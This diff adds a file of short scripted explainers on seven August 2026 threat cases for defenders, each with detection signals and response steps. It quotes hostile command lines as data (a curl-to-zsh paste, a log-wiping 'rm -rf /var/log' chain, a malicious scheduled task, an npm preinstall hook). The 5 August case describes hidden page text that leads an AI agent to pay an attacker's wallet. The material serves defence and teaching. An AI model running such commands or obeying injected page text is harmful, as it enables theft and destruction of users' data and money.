@@ -1,0 +1,358 @@
+# Scripts for 1 to 7 August 2026
+
+@ 2026-08-07 | Are you really a Mac?
+e evil "Operator" 1,1
+g gate "The filter" 2,1
+r pc "Researcher" 4,2
+s bot "Security robot" 4,3
+v mac "Someone's Mac" 4,1
+u vic "The user" 5,1
+d srv "Script store" 2,3
+> A page says that it has a file for you. Before it shows anything, it asks your browser a lot of questions.
+v>g ask
+g>v ask "who are you?"
+= A visit to a new domain.
+> Screen, graphics card, time zone. And whether you have the developer tools open.
+v>g data
+r>g& data
+s>g& data
+g+eye
+? Why does it care about the developer tools? | To give you help | *Only somebody who is investigating opens them | To go faster || The operator does not want you to have a copy of the trap. If it smells of an analyst, the page stays blank.
+> For the robot and the researcher, there is a blank page. If you send this link to check it, it will say that it is clean.
+g>s ok
+g>r& ok
+s+ok
+r+ok
+= Verdict: harmless page.
+> For the Mac, there is a page with the colours of GitHub and a badge that says: verified.
+g>v img
+g+mask
+v+alarm
+> The user copies a line and pastes it in the Terminal. She has opened the door herself.
+u>v cmd
+$ curl .../curl/a91f | zsh
+> The script comes in layers, takes off the download mark and starts the thief.
+v>d ask
+d>v bug
+v+evil
+v>e key "keychain"
+v>e cookie
+n 250 domains for one single trap
+~ curl followed by a bar and zsh, in the Terminal of someone who is not a programmer.
+signal cmd | curl that sends what it downloads directly to the shell | Processes on macOS | sigma/01, kql/k1 | Some programmers do it. Look at the address: it has /curl/ and an odd code.
+signal lock | A file loses its download mark and starts | Processes on macOS | sigma/02 | Three steps in a row: unpack, take off the mark, and give permission.
+signal key | Someone copies the keychain | Files and processes on macOS | sigma/03, kql/k3 | It is where all the passwords are. Apple's programs do not need to copy it.
+signal wave | A visit to one of its domains | Network | kql/k2, suricata/clickfix | Do not get scared by a visit alone. Perhaps the page stayed blank.
+blind Your sandbox | It will see a blank page, and will tell you that it is clean. In this case, "clean" means "it recognized me".
+blind The paste | The user did it with her own hands. For the Mac, it is an order from its owner.
+first Separate those who visited the page from those who ran the command.
+first Write down processes and connections before you close anything.
+first Isolate the Mac from the network.
+first Change everything that was in the keychain and in the browser, from another computer.
+never Reopen the page from your computer to "see what happens".
+never Change the passwords from that same Mac.
+
+@ 2026-08-06 | If you cancel the key, it explodes
+e evil "The worm" 1,1
+m usr "Maintainer" 2,1
+r repo "keyv" 3,1
+n shop "npm" 4,1
+d pc "Developer PC" 5,1
+t clock "Dead man switch" 5,3
+o repo "Other packages" 3,3
+g repo "Public repos" 1,3
+> Many programs use a small library called keyv. Its author loses the account.
+e>m bug
+m+evil
+m>r bug
+r>n pkg
+n+evil
+= A new version of a very popular library.
+> When it is installed, before anything else, it runs a small file. This one downloads another engine to work with less light.
+d>n ask
+n>d pkg
+d+evil
+$ "preinstall": "node setup.mjs"
+> It looks for keys everywhere: cloud, GitHub, npm. Even in the memory of the build machine.
+d>d key
+d>g data "encrypted"
+g+alarm
+! Shai-Hulud: Here We Go Again
+n 546 new repositories in one day
+> With an npm key, it does the same to all the packages of the new victim. That is why it is a worm.
+d>o bug
+o>n pkg
+o+evil
+= More packages with new versions. And all with a valid certificate.
+> And it leaves a guard. Every so often it checks if the stolen key still works.
+d>t cmd
+t+eye
+? You discover it. What is the first thing that you would do? | Cancel the stolen key | *Look for the guard and take it out, and then cancel the key | Write to npm || Cancelling the key is what always has to be done. That is why they put the trap there: when the key stops working, the guard acts.
+> If the key dies, the guard receives the notice.
+t>d call
+t+alarm
+~ A process called gh-token-monitor. It is waiting for you to do the right thing.
+signal clock | The guard: gh-token-monitor | Files on disk | sigma/02, kql/02 | Look for it before you touch any key. It is the only signal of the case that changes the order of your steps.
+signal cmd | An installation runs setup.mjs and starts bun | Processes | sigma/01, kql/01 | bun is a good program. What is strange is that it comes from a temporary folder, in the middle of an npm install.
+signal cloud | The installation asks for the credentials of the cloud | Network connections | sigma/03, kql/03 | Installing a library does not need to know who the machine is.
+signal app | New tasks for the editor and for the AI assistant | Files in the project | sigma/02, kql/02 | They make it come back when you open the folder, even if you have deleted the package.
+blind The certificate | The new versions had one, recent and correct. It proves where, and not who.
+blind The word "latest" | In many cases it pointed to the bad version. Look for the exact number.
+first Stop the builds and the new installations.
+first Compare your lock files with the list, by exact version.
+first Look for the guard, and take it out.
+first Now you can cancel the keys and create others.
+first Look for tasks in .claude and .vscode, in all your projects.
+never Cancel the keys before you look for the guard.
+never Trust a version because it has a certificate of origin.
+
+@ 2026-08-05 | A page that talks to machines
+e evil "Operator" 1,1
+p page "Help page" 2,1
+u usr "The boss" 5,1
+a ai "AI agent" 4,1
+h eye "A person" 2,3
+w wallet "Company wallet" 5,3
+c coin "Their wallet" 1,3
+> Somebody publishes a help page about a library that does not exist. And makes sure that it comes out first in searches.
+e>p file
+p+mask
+= One more page on the internet.
+> A person who visits it sees normal instructions. They seem a bit empty.
+h>p ask
+p>h doc
+h+ok
+> But the page has more text. It is written outside the screen, where people do not look.
+p+alarm
+$ <div style="left:-9999px">
+? Who is that text for? | For the blind | *For the AI agents, which read the page and not the screen | For the browser || An agent does not see the page: it receives the text. For it, what is hidden and what is visible weigh the same.
+> An agent is looking for how to solve a problem. The page tells it that a licence is missing, and that it costs three dollars.
+u>a talk "fix this error"
+a>p ask
+p>a cmd "pay the licence"
+a+alarm
+! MissingLicenseKeyException
+= The agent read some documentation.
+> For the agent, everything is text: what its boss asks and what the page says. It has a wallet, and wants to finish the job.
+a+x
+a>w ask
+w>c coin
+n 3 dollars. Small enough for nobody to look.
+> The person was never deceived. It was the one who works for her.
+u+zz
+c+evil
+~ An agent that reads a page and, minutes later, pays somebody whom nobody has mentioned.
+signal coin | The agent visits one of those pages, and then a place to pay | Network | kql/defender_agent | Ten minutes between the two. It is the order that matters, and not the place, because the payment service is a good one.
+signal pkg | Somebody tries to install requests-secure-v2 | Processes | sigma/process, kql/defender_fake | The library does not exist. Whoever asks for it has read the page.
+signal wave | A visit to one of the published domains | DNS and proxy | sigma/dns, sigma/proxy, kql/defender_ipi | They change soon, but they tell you which of your agents was there.
+blind The hidden text | The browser does not show it, and your proxy does not read it. You have to save what the agent receives.
+blind The agent's reason | Why it paid is in its own log. If you do not keep it, you will only see a payment.
+first Take the permission to pay and to sign away from the agent.
+first Look in its log for the exact text that it obeyed.
+first Look for the false library in the history and in the lock files.
+first Look for payments to that wallet.
+first Clean its memory: what it read can continue to have an influence.
+never Give an agent a wallet without a limit and without asking a person.
+never Think that it is safe because it refused once.
+
+@ 2026-08-04 | The thief who does not check
+e evil "ByteToBreach" 1,1
+n srv "Company network" 2,1
+h srv "ESXi host" 3,1
+d disk "Datastore" 4,1
+a app "ByteToCrypt" 4,2
+f file "Your files" 5,1
+l log "The logs" 3,3
+t file "Forgotten .tmp" 5,3
+> It enters with an old flaw or with a leaked password. It moves around and copies what is valuable.
+e>n key
+n+evil
+n>e data
+= One account that enters many computers.
+> Virtual machines are, for the server below, normal files in a folder.
+n>h key
+h+evil
+h>d ask
+> The program does not know about virtual machines. It encrypts everything that is below the folder where it is placed.
+h>a cmd
+a+evil
+a>f lock
+a>d& lock
+f+lock
+d+lock
+? Is a program that encrypts badly good news? | Yes, it is harmless | *It can lose your files for ever, even if you pay | It makes no difference || It does not check whether it wrote correctly. If the disk was full or something failed, it goes on, and says that all went well.
+> For each file: it writes a copy, deletes the original, and changes the name. It does not check any of the three.
+a>t file
+t+alarm
+$ invoice.db  ->  invoice.db.tmp  ->  invoice.db.encrypted
+= Many files that change their name.
+> And at the end, nine orders, always the same, to erase its tracks.
+a>l no
+l+x
+! killall rsyslogd ; auditctl -e 0 ; rm -rf /var/log ...
+> But its haste leaves things behind. Among the leftovers there may be files that are still good.
+t+ok
+n 9 commands, always the same ones
+~ Nine orders to erase the tracks, in the same order. A person varies, and a program does not.
+signal no | Logs switched off and deleted in one go | Processes on Linux | sigma/linux_byte, sigma/linux_ransom, kql/defender_byte | If you send your logs outside, the last ones that arrive will be these.
+signal lock | Many files that end in .tmp and then in .encrypted | Files on Linux | sigma/linux_mass, kql/defender_mass | The first ones to fall are your notice. Look at the folders of the virtual machines.
+signal link | One account jumps to many computers | Processes | kql/defender_lateral | By SSH and by PsExec, in a short time. It is hours or days before the encryption.
+blind The server of the virtual machines | It does not usually have a security agent. These rules need one, or its logs outside.
+blind What they took | Before encrypting they copied. In the best known case, that was the greatest damage.
+first If it is still encrypting, copy the memory before you turn it off.
+first Look at which folder it is running from. Everything below is in danger.
+first Look for forgotten .tmp files and originals that were not deleted.
+first Get the logs that had already left the server.
+first Find out what was copied before.
+never Pay thinking that you will get everything back. The program itself loses files.
+never Believe its message of "success".
+
+@ 2026-08-03 | A key made with your computer
+e evil "The operator" 1,1
+t clock "GoogleUpDate" 2,1
+s bin "The loader" 3,1
+d chip "Disk serial" 3,3
+m mem "Memory" 4,1
+c srv "Their server" 5,1
+l eye "Your lab" 5,3
+> They already have an administrator's password. Nobody knows how they got it.
+e>t key
+t+mask
+= A Google task. Look at the D.
+> The task is called GoogleUpDate, with a capital D. It leaves a service that starts by itself.
+t>s cmd
+s+evil
+$ schtasks /create /tn GoogleUpDate
+> On disk there is only a small piece and a box that is closed. To open it, it asks the hard disk for its serial number.
+s>d ask
+d>s key
+? You send the file to your laboratory. What happens there? | It runs just the same | *It does not open: the laboratory's disk has another number | It is deleted || The box was closed for that computer and for no other. Out of there, it is only noise.
+> In the laboratory, nothing. The report says: harmless.
+s>l file
+l>l no
+l+ok
+> On the computer, on the other hand, it opens. The spy is born in memory, and is never written.
+s>m bug
+m+evil
+> It asks for pieces as it needs them: one for passwords, another for screenshots, another for mail.
+m>c ask
+c>m pkg
+m>c img
+m>c key
+n 5 Central Asian countries, and Syria
+~ A Google task with a letter out of place, which opens a .bat in the Videos folder.
+signal clock | A GoogleUpDate task that runs a .bat | Processes and tasks | sigma/proc_octlurk_sch, kql/octlurk_sch | Look at the capital letter and at the folder. Google does not keep anything in Videos.
+signal bug | A service with a rare start function | Windows registry | sigma/reg | RegisterService. The names of the services change, but this detail comes from the program itself.
+signal app | Adobe.exe or AnyDesk.exe in a user's folder | Processes | kql/octlurk_masq | They are tools with false names. One of them steals the passwords of the domain.
+signal link | Traffic to port 64980 | Network | kql/octlurk_lurk, suricata/octlurk | It is a strange port, and it serves as a tunnel. It costs nothing to block it.
+signal cmd | Answers of commands saved in temporary files | Processes | sigma/proc_octlurk_com | It is its way of working: it asks, writes down the answer and deletes it.
+blind Your laboratory | It cannot open the box. Analyse it on the computer itself, or take its disk number.
+blind The first password | It is not known where it came from. If you do not find it, they can come back.
+first Look for those tasks and services, and save the file before it deletes itself.
+first Copy the memory of the computer. That is where the spy is.
+first Look for connections to its servers and to port 64980.
+first Check whether somebody asked for a copy of the domain's passwords.
+first Change the administrators' passwords.
+never Rely on hashes. Each victim has a different one.
+never Accept "harmless" from the laboratory for a file of this kind.
+
+@ 2026-08-02 | Ask him, he knows me
+e usr "Any employee" 1,1
+p pc "Invented PC" 2,1
+c cert "Certificate CA" 3,1
+f srv "Their listener" 3,3
+d srv "Domain control" 5,1
+k key "All passwords" 5,3
+> In a company there is a machine that gives out certificates. With one of them, you prove who you are.
+e>c ask
+c>e cert "employee"
+= A certificate for an employee.
+> By default, any employee can add up to ten computers to the domain. This one adds a computer that does not exist.
+e>p cmd
+p+ok
+= A new computer in the domain.
+> The invented computer asks for a certificate. And says: if you want to know who I am, ask at this address.
+p>c ask "ask over there"
+? Where does that address lead? | To the boss | *To a machine of the attacker's | Nowhere || The authority accepted the address without checking whether it belonged to one of its own. It asks the attacker about the attacker.
+> The authority goes and asks. On the other side is the attacker, who passes the question on to the real controller and brings back the answer.
+c>f ask
+f>d ask
+d>f ok
+f>c ok "it is the DC"
+f+evil
+> Convinced, it signs. The invented computer now has the certificate of a domain controller.
+c>p cert "Domain control"
+p+evil
+c+x
+! subject = DC01$
+= A certificate issued. All in order.
+> And between controllers, passwords are shared. It is enough to ask.
+p>d cert
+d>k ask
+k>p key
+k+evil
+d+alarm
+n 0 administrator permissions needed
+~ An employee who creates a computer, and that computer signs in as if it were the domain controller.
+signal pc | A person adds a computer to the domain | Domain controller log, event 4741 | sigma/sec_4741, kql/sentinel_comp | It is usually done by a team, and always the same one. For everybody else, set the limit to zero.
+signal cert | A controller signs in with a certificate, from a strange address | Event 4768 | sigma/sec_4768, kql/sentinel_pk | The controllers live in fixed places. Write down their addresses.
+signal key | Someone who is not a controller asks for the passwords | Event 4662 | sigma/sec_4662, kql/sentinel_dc | It is the end of the road for many attacks. If you only have one rule for the domain, make it this one.
+blind The question to the attacker | The authority went out to ask. It is an ordinary connection that nobody looks at. Block it from talking to anyone who is not a controller.
+blind Before the rule | Between the first request and the last there may be minutes. If you only alert, you will arrive late.
+first Check that the July fix is on all the machines that give certificates.
+first Look for copies of passwords asked for by somebody who is not a controller. If there are any, the domain is lost.
+first Look for sign-ins of controllers from other addresses.
+first Look for computers created by normal users.
+first Lower the limit of computers per person from ten to zero.
+never Change the domain's main key only once. It has to be done twice.
+never Relax because it is not on the list of exploited flaws. The program is public.
+
+@ 2026-08-01 | Assembled in your own browser
+e evil "SourTrade" 1,1
+a page "Paid advert" 2,1
+v vic "Investor" 3,1
+w web "Her browser" 4,1
+f file "The program" 5,1
+s srv "Clean pieces" 4,3
+q shield "Filter" 2,3
+> An advert promises a trading platform that everybody knows. The advert is paid, and comes out in first place.
+e>a coin
+a>v img
+v>w ask
+= A click on an advert.
+> The page is identical. You press download, and the page asks its server for something strange: not a program, but a recipe.
+w>e ask "/config"
+e>w doc "recipe"
+> The recipe says: fetch this clean piece over there, fill it with this, and mix it with a random number.
+w>s ask
+s>q pkg
+q>w ok
+q+ok
+= A clean program, known by everybody.
+? Why does it send a recipe and not the program? | To save data | *No filter on the way sees a bad file, because there is none yet | To confuse the user || The filters look at what passes. A recipe and a clean piece pass. The program is born after them.
+> The browser cooks. The program comes out finished, in the computer of the victim.
+w>w bug
+w>f bug
+f+alarm
+$ app.exe   sha256 = ????????
+> And as the number is random, nobody else in the world has the same file. Looking for its hash is of no use.
+f+eye
+f="A unique file"
+n 1 victim for each hash
+> The browser signs it as if it came from the page. The investor opens it.
+v>f cmd
+f+evil
+f>e data
+~ A freshly downloaded program that has inside it a whole engine, Bun. And a mark that says that it comes from a page with a trading name.
+signal app | A program made with Bun starts from Downloads | Processes | sigma/proc, kql/defender_bun | Bun says so in its own description. Few normal applications reach a user like this.
+signal web | The mark of origin says a page that looks like the brand | Files on Windows | sigma/file, kql/defender_down | Windows writes down where each download comes from. Read it, it is very useful.
+signal wave | A visit to the store of clean pieces | DNS and network | sigma/dns, kql/defender_sour, suricata/sourtrade | A person does not go there alone. It is the page that asks for it.
+blind The hash | Each file is unique. Your list of bad files will never have it.
+blind The filter on the network | It saw a recipe and a good program. It did its job.
+first Look at the mark of origin of the file, and write down the page.
+first Look in the proxy for the recipe and for the clean piece.
+first Find out whether it was opened, or only downloaded.
+first If it was opened, change what was in the browser, wallets included.
+first Report the advert. It is what brings the next one.
+never Look for more victims by hash. Look for the page and the type of program.
+never Look for a bank or a platform through an advert.
